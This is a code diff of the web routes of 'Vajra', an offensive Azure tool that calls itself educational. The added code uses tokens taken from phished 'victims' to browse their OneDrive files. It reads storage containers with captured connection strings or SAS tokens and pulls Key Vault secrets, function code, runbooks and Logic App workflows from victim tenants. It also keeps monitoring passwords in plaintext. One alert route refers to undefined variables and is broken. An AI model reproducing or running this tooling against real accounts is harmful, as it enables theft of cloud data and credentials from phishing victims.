@@ -17,10 +17,9 @@
 # This tool is meant for educational purposes only. 
 # The creator takes no responsibility of any mis-use of this tool.
 
-from flask import render_template, request, send_file, url_for, flash, abort, Response
-from numpy import append
+from flask import render_template, request, send_file, url_for, flash, abort, Response, jsonify
 from werkzeug.utils import redirect
-from vajra import app, db, bcrypt, socketio, emit
+from vajra import *
 from vajra.azure.attacks.phishing import stealerAction, sprayingResult
 from vajra.azure.attacks.spraying import sprayingAttack
 from vajra.azure.specific.storageAccounts import storageEnum
@@ -34,9 +33,14 @@ from sqlalchemy.sql import text
 from flask_login import login_user, current_user, logout_user, login_required
 from datetime import datetime
 from vajra.functions import directory
-import flask, threading, uuid, time
+import flask, threading, uuid, time, html
+from vajra.azure.monitoring.aad import *
+from vajra.azure.specific.storageexplorer import *
 
-db.create_all()
+with app.app_context():
+    db.create_all()
+
+
 
 
 @app.context_processor
@@ -119,12 +123,32 @@ def victims():
     phishlogs = phishingLogs.query.filter_by(uuid=current_user.id).order_by(phishingLogs.temp.desc()).all()
     return render_template("azure/office365/victims.html", form=form, victims=victims, phishedUser=phishedUser, phishlogs=phishlogs)    
 
-@app.route("/azure/office365/oneDrive")
+@app.route("/azure/office365/oneDriveUsers")
 @login_required
-def oneDrive():
-    form = oneDriveForm()
-    oneDrive = OneDrive.query.distinct(OneDrive.filename).filter_by(uuid=current_user.id).all() 
-    return render_template("azure/office365/onedrive.html", form=form, oneDrive=oneDrive)
+def oneDriveUsers():
+    phishedUser = Token.query.filter_by(uuid=current_user.id).distinct()
+    return render_template("azure/office365/oneDriveUserList.html", victims=phishedUser)
+
+@app.route("/azure/office365/oneDrive/<username>")
+@login_required
+def oneDrive(username):
+    path = request.args.get("path")
+    backPath = None
+    accessToken = getNewToken(username)
+    victim = Token.query.filter_by(username=username, uuid=current_user.id).first()
+    victim.accessToken = accessToken
+    db.session.commit()
+    endpoint = 'https://graph.microsoft.com/v1.0/me/drive/root/children'
+    if path is not None and len(path) > 1:
+        endpoint = f'https://graph.microsoft.com/v1.0/me/drive/root:/{path}:/children'
+        if "/" in path:
+            segments = path.split('/')
+            backPath = '/'.join(segments[:-1])
+
+    response = requests.get(endpoint, headers={'Authorization': 'Bearer ' + accessToken})
+    files = response.json().get('value', [])
+
+    return render_template("azure/office365/oneDrive.html", username=username, accessToken=accessToken, files=files, backPath=backPath)
 
 @app.route("/azure/office365/outlook", methods=['GET', 'POST'])
 @login_required
@@ -589,7 +613,7 @@ def azureServicesEnumeration():
         res = startAzServiceEnumeration(form)
         flash(["Azure Ad", res[1]], res[0])
         return redirect(url_for('azureServicesEnumeration'))
-    azureUsers = azureEnumUsers.query.filter_by(uuid=current_user.id).all()
+    azureUsers = azureEnumUsers.query.filter_by(uuid=current_user.id).order_by(azureEnumUsers.temp.desc()).all()
     return render_template("azure/enumeration/azure/azureEnumeration.html", form=form, azureUsers=azureUsers)
 
 
@@ -597,27 +621,42 @@ def azureServicesEnumeration():
 @login_required
 def azureServicesEnumUserSubscription(username):
     azureUsersSubscription = azureEnumSubscriptions.query.filter_by(uuid=current_user.id, username=username).all()
-    return render_template("azure/enumeration/azure/azureEnumSubscription.html", azureUsersSubscription=azureUsersSubscription, username=username)
+    getUsersRoles = azureEnumUserRoleAssignments.query.filter_by(uuid=current_user.id, victim=username, userPrincipalName=username).all()
+    getGraphicalview = getAzureSubscriotionGraphicalview(username)
+    return render_template("azure/enumeration/azure/azureEnumSubscription.html", azureUsersSubscription=azureUsersSubscription, username=username,getUsersRoles=getUsersRoles,getGraphicalview=getGraphicalview)
 
 @app.route("/azure/enumeration/AzureServicesEnumeration/<username>/subscriptions/<subscriptionId>")
 @login_required
 def azureServicesEnumResourceGroups(username, subscriptionId):
     azureUsersResources = azureEnumResourcesGroups.query.filter_by(uuid=current_user.id, username=username, subscriptionId=subscriptionId).all()
-    return render_template("azure/enumeration/azure/azureEnumResourceGroups.html", azureUsersResources=azureUsersResources, username=username, subscriptionId=subscriptionId)
+    subscriptionName = azureEnumSubscriptions.query.filter_by(uuid=current_user.id, subscriptionId=subscriptionId).first()
+    getUsersRoles = azureEnumUserRoleAssignments.query.filter_by(uuid=current_user.id, victim=username, subscription=subscriptionId).order_by(azureEnumUserRoleAssignments.roleName.desc()).all()
+    return render_template("azure/enumeration/azure/azureEnumResourceGroups.html", azureUsersResources=azureUsersResources, username=username, subscriptionId=subscriptionId, getUsersRoles=getUsersRoles, subscriptionName=subscriptionName)
 
 @app.route("/azure/enumeration/AzureServicesEnumeration/<username>/subscriptions/<subscriptionId>/<resourceGroup>")
 @login_required
 def azureServicesEnumResources(username, subscriptionId, resourceGroup):
     azureUsersResources = azureEnumResources.query.filter_by(uuid=current_user.id, username=username, subscriptionId=subscriptionId, resourceGroupName=resourceGroup).all()
-    return render_template("azure/enumeration/azure/azureEnumResourceGroupsResources.html", azureUsersResources=azureUsersResources, username=username,  subscriptionId=subscriptionId)
+    subscriptionName = azureEnumSubscriptions.query.filter_by(uuid=current_user.id, subscriptionId=subscriptionId).first()
+    return render_template("azure/enumeration/azure/azureEnumResourceGroupsResources.html", azureUsersResources=azureUsersResources, username=username, subscriptionName=subscriptionName, subscriptionId=subscriptionId, resourceGroup=resourceGroup)
 
 
 @app.route("/azure/enumeration/AzureServicesEnumeration/AllResources/<username>")
 @login_required
 def azureAllResources(username):
     azureUsersAllResources = azureEnumResources.query.filter_by(uuid=current_user.id, username=username).all()
-    return render_template("azure/enumeration/azure/allResources.html", azureUsersAllResources=azureUsersAllResources, username=username)
+    azureUsersAllResourcescount = azureEnumResources.query.filter_by(uuid=current_user.id, username=username).count()
+    return render_template("azure/enumeration/azure/allResources.html", azureUsersAllResources=azureUsersAllResources, username=username, azureUsersAllResourcescount=azureUsersAllResourcescount)
 
+@app.route("/azure/enumeration/AzureServicesEnumeration/resources/<username>/<resourceGroup>/<subscriptionId>")
+@login_required
+def azureResource(username, resourceGroup, subscriptionId):
+    if "resourceName" in flask.request.args:
+        resourceName = request.args.get("resourceName")
+        getresource = azureEnumResources.query.filter_by(uuid=current_user.id, username=username, resourceName=resourceName, resourceGroupName=resourceGroup, subscriptionId=subscriptionId).with_entities(azureEnumResources.jsonOutput).distinct().first()
+        return getresource.jsonOutput
+    else:
+        return abort(409)
 
 @app.route("/azure/enumeration/AzureServicesEnumeration/deleteAll")
 @login_required
@@ -627,6 +666,13 @@ def azureDeleteAll():
     db.session.query(azureEnumSubscriptions).filter_by(uuid=uuid).delete()
     db.session.query(azureEnumResources).filter_by(uuid=uuid).delete()
     db.session.query(azureEnumUsers).filter_by(uuid=uuid).delete()
+    db.session.query(azureEnumUserRoleAssignments).filter_by(uuid=uuid).delete()
+    db.session.query(azureFunctionApps).filter_by(uuid=uuid).delete()
+    db.session.query(azureAutomationAccountJobs).filter_by(uuid=uuid).delete()
+    db.session.query(azureAutomationAccount).filter_by(uuid=uuid).delete()
+    db.session.query(azureStorageAccountExp).filter_by(uuid=uuid).delete()
+    db.session.query(azureLogicAppsWorkflow).filter_by(uuid=uuid).delete()
+
     db.session.commit()
     return redirect(url_for('azureServicesEnumeration'))
 
@@ -645,7 +691,8 @@ def azureDeleteUserData(username):
 @login_required
 def downloadAzureAdEnumData(victim):
 
-    path = downloadEnumeratedData(repr(victim))
+    path = downloadEnumeratedData(repr(victim).replace("'", ""))
+    
     return send_file(path, as_attachment=True, cache_timeout=0)  
 
 @app.route("/azure/oneDrive/replace/<username>/<id>",  methods=['GET', 'POST'])
@@ -728,23 +775,154 @@ def deleteResults(type):
 
     return abort(404) 
 
-@app.route("/azure/simulator")
-@login_required
-def azure_simulation():
 
-    return render_template("azure/simulator.html")
 
 @app.route("/azure/StorageAccounts",  methods=['GET', 'POST'])
 @login_required
 def azure_storage_accounts():
-    form = storageEnumeration()
+    form = storageExpSpecifics()
     if form.validate_on_submit():
-        insert_storage_accounts_config(form)
-    config = azureStorageAccountConfig.query.filter_by(uuid=current_user.id).first()
-    status = specificAttackStatus.query.filter_by(uuid=current_user.id).first()
-    logs = specificAttackStorageLogs.query.filter_by(uuid=current_user.id).order_by(specificAttackStorageLogs.temp.desc()).all()
-    results = specificAttackStorageResults.query.filter_by(uuid=current_user.id).all()
-    return render_template("azure/specific/storageAccounts.html", form=form, config=config, status=status, logs=logs, results=results)
+        connection_string = form.connectionString.data
+        sasToken = form.sasToken.data
+        account_name = ""
+        if connection_string:
+            for item in connection_string.split(";"):
+                if "AccountName=" in item:
+                    account_name = item.split("AccountName=")[1]
+                    break
+        if sasToken:
+            parsed_url = urlparse(sasToken)
+            domain = parsed_url.netloc
+            account_name = (parsed_url.netloc).split(".")[0]
+            sas = (sasToken).split("?")[1]
+
+            sasToken = f"https://{domain}?{sas}"
+
+        check_account = azureSpecificStorageAccountExp.query.filter_by(uuid=current_user.id, account_name=account_name).all()
+        if check_account:
+            azureSpecificStorageAccountExp.query.filter_by(uuid=current_user.id, account_name=account_name).delete()
+            db.session.commit()
+        db.session.add(azureSpecificStorageAccountExp(uuid=current_user.id, account_name=account_name, connection_string_1=connection_string, sasToken=sasToken))
+        db.session.commit()
+        return redirect(url_for('azure_storage_accounts'))
+    
+    results = azureSpecificStorageAccountExp.query.filter_by(uuid=current_user.id).order_by(azureSpecificStorageAccountExp.id.desc()).all()
+
+    return render_template("azure/specific/storageAccounts.html", form=form, results=results)
+
+@app.route("/azure/enumeration/specific/storageAccount/<account_name>")
+@login_required
+def azureSpecificStorageDashboard(account_name):
+    sa = azureSpecificStorageAccountExp.query.filter_by(uuid=current_user.id, account_name=account_name).first()
+    
+    containers = []
+    fileshares = []
+    if sa.connection_string_1:
+        containers = list_containers(sa.connection_string_1)
+        fileshares = list_fileshares(sa.connection_string_1)
+    if sa.sasToken:
+        dataType = identity_data_type(sa.sasToken)
+        if dataType == "blob":
+            parsed_url = urlparse(sa.sasToken)
+            domain = parsed_url.netloc
+            containers = list_containers_sasToken(sa.sasToken)
+            
+            #results = get_files_and_folders_container_sas_token(sa.sasToken, "")
+            #return render_template("azure/specific/azureSpecificStorageContainer.html", results = results, account_name=account_name, container=domain, folder_path="")
+    return render_template("azure/specific/azureSpecificStorageDashboard.html", containers=containers, fileshares=fileshares, account_name=account_name)
+
+@app.route("/azure/enumeration/specific/storageAccount/<account_name>/containers/<container>")
+@login_required
+def azureSpecificStorageContainers(container, account_name):
+    folder_path = request.args.get("folder_path")
+    
+    if folder_path is not None:
+        sa = azureSpecificStorageAccountExp.query.filter_by(uuid=current_user.id, account_name=account_name).first()
+        connectionString = sa.connection_string_1
+        sasToken = sa.sasToken
+        if connectionString:
+            key = ""
+            for item in connectionString.split(";"):
+                if "AccountKey=" in item:
+                    key = item.split("AccountKey=")[1]
+            
+            results = files_from_folder_containers(container, connectionString, folder_path, key)
+        elif sasToken:
+            sas_token = sa.sasToken
+            if sas_token.endswith('/'):
+                sas_token = sas_token[:-1]
+
+            if '?' in sas_token:
+                sas_token_parts = sas_token.split('?')
+                sas_token = sas_token_parts[0] + '/' + container + '?' + sas_token_parts[1]
+            else:
+                sas_token = sas_token + '/' + container
+            results = get_files_and_folders_container_sas_token(sas_token, folder_path)
+
+        return render_template("azure/specific/azureSpecificStorageContainer.html", results = results, account_name=account_name, container=container, folder_path=folder_path)
+    else:
+        return abort(409)
+
+@app.route("/azure/enumeration/specific/storageAccount/<account_name>/fileshare/<fileshare>")
+@login_required
+def azureSpecificStorageFileShares(account_name, fileshare):
+    folder_path = request.args.get("folder_path")
+    
+    if folder_path is not None:
+        sa = azureSpecificStorageAccountExp.query.filter_by(uuid=current_user.id, account_name=account_name).first()
+        connectionString = sa.connection_string_1
+        results = get_files_and_folders_fileshares(connectionString, fileshare, folder_path )
+        
+        return render_template("azure/specific/azureSpecificStorageFileshares.html", results = results, account_name=account_name, fileshares=fileshare, folder_path=folder_path)
+    else:
+        return abort(409)
+
+    return render_template("azure/specific/azureSpecificStorageFileshares.html", fileshares=fileshares, account_name=account_name)
+
+@app.route("/azure/StorageAccounts/<account_name>/delete",  methods=['POST'])
+@login_required
+def azure_storage_accounts_Delete(account_name,  methods=['POST']):
+    azureSpecificStorageAccountExp.query.filter_by(uuid = current_user.id, account_name=account_name).delete()
+    db.session.commit()
+
+    return redirect(url_for('azure_storage_accounts'))
+
+@app.route("/azure/Keyvaults",  methods=['GET', 'POST'])
+@login_required
+def azureKeyVaultroute():
+    form = keyvault()
+    if form.validate_on_submit():
+        vault_name = form.name.data
+        token = form.token.data
+        vault_check = azureSpecificKeyVault.query.filter_by(uuid=current_user.id, vault_name=vault_name).first()
+        if vault_check:
+            azureSpecificKeyVault.query.filter_by(uuid=current_user.id, vault_name=vault_name).delete()
+            db.session.commit()
+            
+        listKeyVaults(current_user.id, token, vault_name)
+
+    keyvaults = azureSpecificKeyVault.query.filter_by(uuid=current_user.id).all()
+
+    return render_template("azure/specific/keyvault.html", form=form, keyvaults=keyvaults)
+
+@app.route("/azure/Keyvaults/<vault_name>/delete",  methods=['POST'])
+@login_required
+def azureKeyvaultDelete(vault_name):
+    azureSpecificKeyVault.query.filter_by(uuid=current_user.id, vault_name=vault_name).delete()
+    db.session.commit()
+    return redirect(url_for('azureKeyVaultroute'))
+
+# @app.route("/azure/StorageAccounts",  methods=['GET', 'POST'])
+# @login_required
+# def azure_storage_accounts():
+#     form = storageEnumeration()
+#     if form.validate_on_submit():
+#         insert_storage_accounts_config(form)
+#     config = azureStorageAccountConfig.query.filter_by(uuid=current_user.id).first()
+#     status = specificAttackStatus.query.filter_by(uuid=current_user.id).first()
+#     logs = specificAttackStorageLogs.query.filter_by(uuid=current_user.id).order_by(specificAttackStorageLogs.temp.desc()).all()
+#     results = specificAttackStorageResults.query.filter_by(uuid=current_user.id).all()
+#     return render_template("azure/specific/storageAccounts.html", form=form, config=config, status=status, logs=logs, results=results)
 
 @app.route("/azure/StorageAccounts/enum/<action>")
 @login_required
@@ -817,7 +995,7 @@ def deleteLogs(name):
         return redirect(url_for('azure_storage_accounts'))
          
 
-@app.route("/azure/enumeration/AzureAdEnumeration/status/<victimId>")
+@app.route("/azure/enumeration/AzureAdEnumeration/statusa/<victimId>")
 @login_required
 def azureAdEnumStatus(victimId):
     victim = azureAdEnumeratedUserProfile.query.filter_by(uuid=current_user.id, id=victimId).first()
@@ -828,6 +1006,131 @@ def azureAdEnumStatus(victimId):
 def azureEnumStatus(victim):
     victim = azureEnumUsers.query.filter_by(uuid=current_user.id, username=victim).first()
     return victim.status
+
+@app.route("/azure/enumeration/AzureEnumeration/<victim>/subscriptions/<subscriptionId>/<resourceGroup>/storageAccount/<account_name>")
+@login_required
+def azureEnumStorageAccount(victim, account_name, subscriptionId, resourceGroup):
+    sa = azureStorageAccountExp.query.filter_by(uuid=current_user.id, victim=victim, account_name=account_name).first()
+    containers = json.loads(sa.containers)
+    fileshares = json.loads(sa.fileshares)
+    con_1 = sa.connection_string_1
+    con_2 = sa.connection_string_2
+    
+    return render_template("azure/specific/storageAccountsExp.html", containers=containers, fileshares=fileshares, account_name=account_name, 
+                           victim=victim, subscriptionId=subscriptionId,resourceGroup=resourceGroup, connection_string_1=con_1, connection_string_2=con_2)
+
+@app.route("/azure/enumeration/AzureEnumeration/<victim>/subscriptions/<subscriptionId>/<resourceGroup>/storageAccount/<account_name>/container/<container>")
+@login_required
+def azureEnumStorageAccountContainer(victim, account_name, container, subscriptionId, resourceGroup):
+    folder_path = request.args.get("folder_path")
+    
+    if folder_path is not None:
+        sa = azureStorageAccountExp.query.filter_by(uuid=current_user.id, victim=victim, account_name=account_name).first()
+        
+        connectionString = sa.connection_string_1
+        if connectionString == None:
+            flash(["Azure", f"You do not have access"], "error")
+            return redirect(url_for('azureEnumStorageAccount', victim=victim, account_name=account_name, subscriptionId=subscriptionId, resourceGroup=resourceGroup))
+        key = sa.key_1
+        results = files_from_folder_containers(container, connectionString, folder_path, key)
+        
+        return render_template("azure/specific/containers.html", results = results, account_name=account_name, victim=victim, container=container, folder_path=folder_path, subscriptionId=subscriptionId,resourceGroup=resourceGroup)
+    else:
+        return abort(409)
+
+@app.route("/azure/enumeration/AzureEnumeration/<victim>/subscriptions/<subscriptionId>/<resourceGroup>/storageAccount/<account_name>/fileshares/<filesharename>")
+@login_required
+def azureEnumStorageAccountFileshares(victim, account_name, filesharename, subscriptionId, resourceGroup):
+    folder_path = request.args.get("folder_path")
+    
+    if folder_path is not None:
+        sa = azureStorageAccountExp.query.filter_by(uuid=current_user.id, victim=victim, account_name=account_name).first()
+        connectionString = sa.connection_string_1
+
+        if connectionString == None:
+            flash(["Azure", f"You do not have access"], "error")
+            return redirect(url_for('azureEnumStorageAccount', victim=victim, account_name=account_name, subscriptionId=subscriptionId, resourceGroup=resourceGroup))
+        
+        results = get_files_and_folders_fileshares(connectionString, filesharename, folder_path )
+        
+        return render_template("azure/specific/fileshares.html", results = results, account_name=account_name, victim=victim, fileshares=filesharename, folder_path=folder_path, subscriptionId=subscriptionId, resourceGroup=resourceGroup)
+    else:
+        return abort(409)
+
+@app.route("/azure/enumeration/AzureEnumeration/<victim>/subscriptions/<subscriptionId>/<resource_group>/keyvault/<vault_name>")
+@login_required
+def azureEnumKeyvaultGET(victim, vault_name, subscriptionId, resource_group):
+    keyvault_data = azureKeyVault.query.filter_by(uuid=current_user.id, victim=victim, vault_name=vault_name, resource_group=resource_group, subscriptionId=subscriptionId).first()
+
+    keys = json.loads(keyvault_data.keys)
+    secrets = json.loads(keyvault_data.secrets)
+    certificates = json.loads(keyvault_data.certificates)
+
+    return render_template("azure/specific/azurekeyvault.html", subscriptionId=subscriptionId, resourceGroup=resource_group, keys=keys, victim=victim, secrets=secrets, certificates=certificates, vault_name=vault_name)
+
+@app.route("/azure/enumeration/AzureEnumeration/<victim>/subscriptions/<subscriptionId>/<resource_group>/functionApps/<function_app>")
+@login_required
+def azureEnumFunctionApps(victim, function_app, subscriptionId, resource_group):
+    functions = []
+    func_app_name = ""
+    code = ""
+    funcs = azureFunctionApps.query.filter_by(uuid=current_user.id, victim=victim, function_app=function_app, 
+                                              resource_group=resource_group, subscriptionId=subscriptionId).with_entities(azureFunctionApps.functions).distinct().all()
+
+    if "functions" in flask.request.args:
+        func_app_name = request.args.get('functions')
+        
+        functions = azureFunctionApps.query.filter_by(uuid=current_user.id, victim=victim, function_app=function_app,resource_group=resource_group, subscriptionId=subscriptionId, functions=func_app_name).all()
+        if "file_name" in flask.request.args:
+            file_name = request.args.get('file_name')
+            code = azureFunctionApps.query.filter_by(uuid=current_user.id, victim=victim, function_app=function_app,resource_group=resource_group, subscriptionId=subscriptionId, functions=func_app_name, file_name=file_name).first()
+            #print(current_user.id, victim, function_app, resource_group, subscriptionId, func_app_name, file_name)
+            return html.escape(code.code)
+    return render_template("azure/specific/function_apps.html", subscriptionId=subscriptionId, resourceGroup=resource_group, funcs=funcs, victim=victim, function_name=function_app, functions=functions, func_app_name=func_app_name, code=code)
+    
+@app.route("/azure/enumeration/AzureEnumeration/<victim>/subscriptions/<subscriptionId>/<resource_group>/automationAccount/<automationAccount>")
+@login_required
+def azureAutoAccount(victim, subscriptionId, resource_group, automationAccount):
+    search = ""
+    if "search" in flask.request.args:
+        search = request.args.get('search')
+        
+    
+    runbooks = azureAutomationAccount.query.filter_by(uuid=current_user.id, subscriptionId=subscriptionId, resource_group=resource_group, 
+                                                      automationAccount=automationAccount, victim=victim).filter(azureAutomationAccount.code.contains(search)).all()
+    jobs = azureAutomationAccountJobs.query.filter_by(uuid=current_user.id, subscriptionId=subscriptionId, resource_group=resource_group, AccountName=automationAccount,
+                                                    victim=victim).all()
+    if "runbook" in flask.request.args:
+        runbook = request.args.get('runbook')
+        code = azureAutomationAccount.query.filter_by(uuid=current_user.id, subscriptionId=subscriptionId, resource_group=resource_group, 
+                                                    automationAccount=automationAccount, victim=victim, runbook=runbook).with_entities(azureAutomationAccount.code).first()
+        return code.code 
+
+    return render_template("azure/specific/automationAccount.html", subscriptionId=subscriptionId, resourceGroup=resource_group,victim=victim, automationAccount=automationAccount, runbooks=runbooks, jobs=jobs)
+
+
+@app.route("/azure/enumeration/AzureEnumeration/<victim>/subscriptions/<subscriptionId>/<resource_group>/LogicAppWorkflows/<LogicAppName>")
+@login_required
+def azureLogicAppWorkflows(victim, subscriptionId, resource_group, LogicAppName):
+
+    workflows = azureLogicAppsWorkflow.query.filter_by(uuid=current_user.id, subscriptionId=subscriptionId, resource_group=resource_group, 
+                                                      logicAppName=LogicAppName, victim=victim).all()
+    
+
+    return render_template("azure/specific/workflows.html", subscriptionId=subscriptionId, resourceGroup=resource_group,victim=victim, workflows=workflows, LogicAppName=LogicAppName)
+
+
+@app.route("/azure/enumeration/AzureEnumeration/<victim>/subscriptions/<subscriptionId>/<resource_group>/LogicAppWorkflows/<LogicAppName>/workflow/<workflow>")
+@login_required
+def azureLogicAppWorkflowsData(victim, subscriptionId, resource_group, LogicAppName, workflow):
+
+    workflow = azureLogicAppsWorkflow.query.filter_by(uuid=current_user.id, subscriptionId=subscriptionId, resource_group=resource_group, 
+                                                      logicAppName=LogicAppName, victim=victim, workflowName=workflow).first()
+    
+    workflowData = json.dumps(json.loads(workflow.workflowData), indent=4)
+    print(workflowData)
+    return workflowData
+
 
 @app.route("/azure/enumeration/logs")
 @login_required
@@ -905,6 +1208,62 @@ def command(log):
             emit('message', {'msg': phishlogs})
             time.sleep(1)
 
+
+
+
+@app.route("/azure/monitoring", methods=['GET', 'POST'])
+@login_required
+def azureMonitoring():
+    form = azure_monitoring()
+    if form.validate_on_submit():
+        tenantid = getTenantId(form.email.data)
+        config = azureMonitoringConfig(uuid=current_user.id, email=form.email.data, password=form.password.data, tenantid=tenantid)
+        db.session.add(config)
+        db.session.commit()
+
+    configs = azureMonitoringConfig.query.filter_by(uuid=current_user.id).order_by(azureMonitoringConfig.id.desc()).all()
+
+    return render_template("azure/monitoring/monitoring_dashboard.html", form=form, configs=configs)
+
+@app.route("/azure/monitoring/list")
+@login_required
+def azureMonitoringConfigList():
+    values = azureMonitoringConfig.query.filter_by(uuid=current_user.id).order_by(azureMonitoringConfig.id.desc()).all()
+    configs = [{"id":value.id, "email":value.email, "tenantid":value.tenantid} for value in values]
+    
+    return jsonify(configs)
+
+@app.route("/azure/monitoring/<ID>")
+@login_required
+def azureMonitoringById(ID):
+    config = azureMonitoringConfig.query.filter_by(uuid=current_user.id, id=ID).first()
+    email = config.email
+    password = config.password
+    tenantId = config.tenantid
+    #data = startAzureAdMonitoring(tenantId, email, password, "all")
+    return render_template("azure/monitoring/monitoring_id.html", Id=ID)
+
+@app.route("/azure/monitoring/<ID>/<logtype>")
+@login_required
+def azureMonitoringByIdGetLog(ID, logtype):
+    config = azureMonitoringConfig.query.filter_by(uuid=current_user.id, id=ID).first()
+    email, password, tenantId = config.email, config.password, config.tenantid
+    data = startAzureAdMonitoring(tenantId, email, password, logtype)
+    return data
+
+@app.route("/azure/monitoring/<ID>/<logtype>/alerts/start")
+@login_required
+def azureMonitoringByIdGetLog_Alerts(ID, logtype):
+    config = azureMonitoringConfig.query.filter_by(uuid=current_user.id, id=ID).first()
+    email, password, tenantId = config.email, config.password, config.tenantid
+    data = sign_ins_logsAlertStart(current_user.id, tenant_id, username, password)
+    return ""
+
+@app.route("/azure/monitoring/<ID>/<logtype>/alerts/stop")
+@login_required
+def azureMonitoringByIdGetLog_Alerts_stop(ID, logtype):
+    sign_ins_logsAlerts_stop()
+    return ""
 ################################################################################################################################################
 ################################################################################################################################################
 
